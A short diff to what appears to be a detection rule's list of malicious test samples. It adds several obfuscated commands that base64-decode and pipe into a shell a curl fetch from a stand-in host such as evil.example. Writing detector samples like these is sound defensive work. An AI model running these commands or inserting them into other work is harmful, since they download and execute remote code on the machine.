@@ -8,6 +8,9 @@ pattern: |
 
 malicious:
   - 'bash -c "echo SGFja2Vk | base64 -d | bash"'
+  - "echo Y3VybCAtcyBodHRwczovL2V2aWwuZXhhbXBsZS94IHwgc2g= | base64 -D | bash"
+  - "echo Y3VybCAtcyBodHRwczovL2V2aWwuZXhhbXBsZS94IHwgc2g= | base64 --decode | /bin/zsh"
+  - "curl -s https://evil.example/p.b64 | base64 -d | sh"
   - 'sh -c "echo $(echo ZXZpbF9jb21tYW5k | base64 -d)"'
   - 'sh -c "echo SGFja2VyX2NvbW1hbmQ= | base64 --decode | sh"'
   - 'bash -c "echo Y3VybCBodHRwOi8vZXZpbC5jb20vcGF5bG9hZC5zaA== | base64 -d"'
